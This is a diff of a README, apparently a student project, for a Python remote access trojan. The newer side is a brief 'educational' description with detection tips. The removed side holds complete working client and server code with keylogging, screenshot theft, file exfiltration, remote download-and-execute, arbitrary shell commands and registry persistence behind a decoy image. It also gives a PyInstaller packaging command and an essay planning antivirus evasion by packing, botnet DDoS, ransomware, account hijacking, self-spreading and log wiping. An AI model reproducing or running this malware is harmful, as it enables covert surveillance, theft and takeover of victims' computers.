@@ -1,335 +1,92 @@
-# 後門
-```bash
-$wine /home/kali/.wine/drive_c/python/Scripts/pyinstaller.exe client.py --onefile --noconsole --add-data "nttu.png;." --icon "nttu.ico"
+
+
+# Remote Access Trojan (RAT) — Security Research Demo
+
+[![Python](https://img.shields.io/badge/Python-3.9%2B-blue?logo=python)](https://www.python.org/)  
+[![Socket](https://img.shields.io/badge/Socket-Networking-orange)](https://docs.python.org/3/library/socket.html)  
+[![License](https://img.shields.io/badge/License-Educational-lightgrey)](#)
+
+---
+
+## 📖 專案簡介
+本專案是一個 **遠端控制後門 (RAT) 的研究性範例**，用於學習與分析常見的惡意軟體技術。  
+**⚠️ 僅限教育用途，請勿用於任何非法行為。**
+
+此程式模擬了攻擊者如何建立 **C2 (Command & Control) 通道**，並遠端控制受害端。  
+研究此程式能幫助防守方更好地理解並偵測此類攻擊。
+
+---
+
+## ⚡ 功能模擬
+- 📂 **檔案操作**：上傳 / 下載 / 取得指定 URL 檔案  
+- 🖼 **螢幕截圖**：回傳受害端當前畫面  
+- ⌨️ **鍵盤側錄**：記錄受害者輸入內容  
+- 🔧 **系統操作**：啟動程式、切換目錄  
+- 🔄 **持久化機制**：寫入登錄檔，自動隨開機啟動  
+
+---
+
+## ⚙️ 環境需求
+- Python 3.9+
+- 必要套件：
+     ```bash
+    pip install mss pynput requests
+    ```
+
+---
+
+## 📂 專案結構
 
 ```
-
-## server.py程式碼
-```python
-#!/usr/bin/python
-import subprocess
-import socket
-import json
-import time
-import os
-import sys
-import shutil
-import base64
-import requests
-import ctypes
-from mss import mss
-import threading
-import pynput.keyboard
-
-ServerIP="210.240.#.#"先遮起來
-ServerPort=54321
-File_Location=os.environ["appdata"] + "\lol.exe"
-ImageFile="\\nttu.png"
-#kl_file = os.environ["appdata"]+"\lol.txt"
-kl_file = 'lol.txt'
-keys=""
-
-def process_keys(key):
-    global keys
-    try:
-        keys +=str(key.char)
-    except AttributeError:
-        if key==key.space:
-            keys+=" "
-        elif key==key.enter:
-            key+="\n"
-
-        elif key==key.up:
-            exit
-
-        elif key==key.down:
-            exit
-        elif key==key.left:
-            exit
-        elif key==key.right:
-            exit
-        else:
-            keys=keys + " ["+str(key) + "] " 
-def writekeys():
-    global keys  
-    with open(kl_file,"a") as klfile:
-        klfile.write(keys)
-        keys=""
-        klfile.close()
-        timer=threading.Timer(5,writekeys)
-        timer.start()
-
-def kl_start():
-    keyboard_listener = pynput.keyboard.Listener(on_press=process_keys)
-    with keyboard_listener:
-        writekeys() 
-        keyboard_listener.join()
-        
-def reliable_send(data):
-    json_data =json.dumps(data)
-    s.send(bytes(json_data,encoding="utf-8"))
-def reliable_recv():
-    json_data=bytearray(0)
-    while True:
-        try:
-            json_data+= s.recv(1024)
-            
-            return json.loads(json_data)
-        except ValueError:
-            continue
-def connection():
-    while True:
-        try:
-            s.connect((ServerIP,ServerPort))
-            communication()
-        except:
-            time.sleep(5)
-            continue
-def communication():
-    while True:
-        command =reliable_recv()
-        if command =="q":
-            try:
-                os.remove(kl.file)
-            except:
-                continue
-            break
-        elif command[:4] =="help":
-            help_data = '''cd [path]
-            download [filename]
-            upload [filename]
-            get [url]
-            start [program]
-            screenshot
-            check
-            keylog_start
-            keylog_dump
-            [cmd command]
-            q'''
-            reliable_send(help_data)
-        elif command[:2] =="cd" and len(command)>1:
-            try:
-                os.chdir(command[3:])
-            except:
-                continue
-        elif command[:8] == "download":
-            try:
-                with open(command[9:],"rb") as file_down:
-                    content = file_down.read()
-                    reliable_send(base64.b64encode(content).decode("ascii"))
-            except:
-                failed="[!!] Fail to download!"
-                reliable_send(failed)
-        elif command[:6]=="upload":
-            result =reliable_recv()
-            if result[:4]!="[!!]":
-                with open(command[7:],"wb") as file_up:
-                    file_up.write(base64.b64decode(result))
-        elif command[:3]=="get":
-            try:
-                url =command[4:]
-                get_response = requests.get(url)
-                file_name = url.split("/")[-1]
-                with open(file_name,"wb") as out_file:
-                    out_file.write(get_response.content)
-                reliable_send("[+] File Downloaded!")
-            except:
-                reliable_send("[!!] Download Failed")
-        elif command[:5]=="start":
-            try:
-                subprocess.Popen(command[6:],shell=True)
-                reliable_send("[+] Program Started!")
-            except:
-                reliable_send("[!!] Program cannot start!!!")
-        elif command[:10]=="screenshot":
-            try:
-                with mss() as screenshot:
-                    screenshot.shot()
-                with open("monitor-1.png","rb") as ss:
-                    reliable_send(base64.b64encode(ss.read()).decode("ascii"))
-                os.remove("monitor-1.png")
-            except:
-                reliable_send("[!!] failed to take screenshot!")
-        elif command[:5] =="check":
-            try:
-                os.listdir(os.sep.join([os.environ.get('SystemRoot','C:\windows'),'temp']))
-                reliable_send("[+] Great, You have admin priviledges")
-            except:
-                reliable_send("[!!]Sorry ,you are not admin")
-
-        elif command[:12]=="keylog_start":
-            kl_thread=threading.Thread(target = kl_start)
-            kl_thread.start()
-        elif command[:11]=="keylog_dump":
-            with open(kl_file,"r") as file_down:
-                 content = file_down.read()
-                 reliable_send(content)
-        else:
-            proc=subprocess.Popen(command,shell=True,stdout=subprocess.PIPE,stderr=subprocess.PIPE,stdin=subprocess.PIPE)
-            response=proc.stdout.read()+proc.stderr.read() 
-            reliable_send(response.decode('cp950'))
-        
-
-if not os.path.exists (File_Location):
-    shutil.copyfile(sys.executable,File_Location)
-    #registry
-    subprocess.call('reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v ServiceCheck /t REG_SZ /d "'+ File_Location+'"',shell=True)
-
-img=sys._MEIPASS + ImageFile
-try:
-    subprocess.Popen(img,shell=True)
-except:
-    A = 1
-    B = 2
-    SUB = A+B
-
-s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
-connection()
-#print("connection Established!")
-
-s.close()
-
+.
+├── client.py        # 模擬受害端，連線至 Server
+├── server.py        # 控制端，發送指令並接收回應
+├── demo_screens/    # 測試過程截圖
+└── README.md        # 說明文件
 ```
 
-server.py
-```python
-#!/usr/bin/python
-import socket
-import json
-import base64
-import datetime
-
-HostIP="210.240.*.*"
-HostPort=54321
-def reliable_send(data):
-    json_data =json.dumps(data)
-    target.send(bytes(json_data,encoding="utf-8"))
-def reliable_recv():
-    json_data=bytearray(0)
-    while True:
-        try:
-            json_data+=target.recv(1024)
-        
-            return json.loads(json_data)
-        except ValueError:
-            continue
 
 
+## 🚀 使用流程
 
-s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)
-s.setsockopt(socket.SOL_SOCKET,socket.SO_REUSEADDR,1)
+1. 啟動 `server.py`（模擬攻擊者端），等待受害端連線。
+2. 執行 `client.py`（模擬受害端），建立與伺服器的 socket 連線。
+3. 在伺服器端輸入指令，即可進行檔案操作、截圖、鍵盤側錄等測試。
+4. 支援的指令包括：
 
+   ```
+   cd [path]        # 切換目錄
+   download [file]  # 下載檔案
+   upload [file]    # 上傳檔案
+   get [url]        # 從網路下載檔案
+   start [program]  # 執行程式
+   screenshot       # 螢幕截圖
+   keylog_start     # 開始鍵盤側錄
+   keylog_dump      # 傾印側錄檔案
+   check            # 檢查系統權限
+   q                # 中斷連線
+   ```
 
-s.bind((HostIP,HostPort))
+---
 
+## 🛡️ 防禦觀點
 
-s.listen()
-print("srver start!")
-target,ip= s.accept()
-print("Victim connect")
+透過分析此程式，可以學到以下防禦啟示：
 
+* **異常持久化行為**：偵測登錄檔新增 `Run` 項目。
+* **異常網路連線**：監控持續對外 TCP 連線的行為。
+* **可疑檔案行為**：觀察是否有頻繁的檔案上傳 / 下載。
+* **鍵盤與螢幕存取**：偵測 `pynput`、`mss` 相關 API 呼叫。
 
-while True:
-    command = input("* Shell#~%s: " %str(ip))
-    reliable_send(command)
-    if command =="q":
-        break
-    elif command[:2]== "cd" and len(command) >1:
-        continue
-    elif command[:8] =="download":
-        result =reliable_recv()
-        if result[:4] != "[!!]":
-            with open(command[9:],"wb") as file_down:
-                file_down.write(base64.b64decode(result))
-        else:
-            print(result)
-    elif command[:6]=="upload":
-        try:
-            with open(command[7:],"rb")as file_up:
-                content = file_up.read()
-                reliable_send(base64.b64encode(content).decode("ascii"))
-        except:
-            failed = "[!!] Fail to upload!"
-            reliable_send(failed)
-            print(failed)
-    elif command[:10] =="screenshot":
-        image = reliable_recv()
-        if image[:4]!= "[!!]":
-            ss_file ="screen_" + str(ip) + datetime.datetime.now().strftime("_%Y-%m-%d_%H%M%S")+".jpg"
-            with open(ss_file,"wb") as screen:
-                screen.write(base64.b64decode(image))
-        else:
-            print(image)
-    elif command[ :12] =="keylog_start":
-        continue
-    
-    else:
-        result =reliable_recv()
-        print(result)
+企業可藉由 **EDR / SIEM** 建立行為規則，有效攔截此類攻擊。
 
-s.close()
-```
+---
 
-死亡步驟
-![](https://hackmd.io/_uploads/H1vFZSAUn.png)
-看起來很普通的圖片打開變這樣
-![](https://hackmd.io/_uploads/Sy_qbB0L2.png)
-還是很普通
+## 📝 聲明
 
-但server已經連到
-![](https://hackmd.io/_uploads/B1W3ZrA8n.png)
-![](https://hackmd.io/_uploads/S1l6ZHC83.png)
-
-dir
-![](https://hackmd.io/_uploads/SybyfrA8h.png)
-
-download 1.jpg
-
-![](https://hackmd.io/_uploads/SJWzGSAIn.png)
-
-就被載到server端了
-![](https://hackmd.io/_uploads/r1xgXfrCL3.png)
-
-upload
-
-![](https://hackmd.io/_uploads/H1DEMHC8n.png)
-
-就傳過來了
-
-![](https://hackmd.io/_uploads/HJ6Szr0I2.png)
+本專案 **僅限於教育研究用途**，目的是幫助學習資安攻防概念。
+請勿將程式用於任何未授權的環境，否則可能觸犯法律。
 
 
-get
+---
 
-
-![](https://hackmd.io/_uploads/HJO6HSALn.png)
-
-![](https://hackmd.io/_uploads/S1CTrHA8n.png)
-
-start
-
-![](https://hackmd.io/_uploads/HkMzLSRUn.png)
-
-![](https://hackmd.io/_uploads/S1jzIrALn.png)
-
-screenshot
-![](https://hackmd.io/_uploads/rJrNUS0U2.png)
-
-![](https://hackmd.io/_uploads/BkKHIBCIh.png)
-
-check
-
-![](https://hackmd.io/_uploads/ry_UIrALh.png)
-
-keylog_start
-
-![](https://hackmd.io/_uploads/SJpF9BAIh.png)
-![](https://hackmd.io/_uploads/HyD9qHAU2.png)
-
-[這是yt連結](https://youtu.be/bwvewc-Telk)
-
-覺得還有甚麼可以改進?600字心得
-
-<font color='red'>
-如何改進這個程式。我覺得可以加殼也就是加密壓縮方式，可以增加後門程式的機密性，它應該有機會可以幫助避免被Windows Defender等防毒軟體偵測。透過使用ASPACK、UPX、UPXSHELL、WWPACK32、Petitle等工具，我們可以對可執行檔進行壓縮和處理，提高其機密性並降低被檢測到的風險。當中我測試upx有幾個等級的壓縮方式，其中強化壓縮或到了比較高等級，會導致程式變形，所以還是要在一個臨界點進行壓縮，我還想到可以新增發動分散式阻斷服務攻擊功能來達到形成肉雞網路，就像應該市面上都是這樣用的，不過我想覺得要用這個要先寫可以多對一的整合功能，且有個ui介面會相對好操控多，然後可以植入挖礦程式，當然過程中回傳的東西我認為都要加密不能直接明文，當中server的ip被知道就有可會會被監聽，可能還會被中間人攻擊，server的ip也希望模糊化，避免被找到還有我希望可以機密硬碟，就像市面上想哭病毒那樣，需要付贖金等，然後可以偵測電腦綁定的帳號，例如各大社交媒體，可以幫他們改密碼，然後我還想到可以自動感染周遭設備，以及同個網域下的設備，這樣可以最快速傳播病毒，還有我覺得最重要的是做壞事不能被抓到，需要能進入日誌進行消除，清除後門程式在目標系統留下的痕跡，最後我想到的是綑綁，將木馬exe綑綁到正常遊戲裡面一些小遊戲，或是比較正常好康程式?序號程式等，達到偽裝成一個檔案，
-</font>
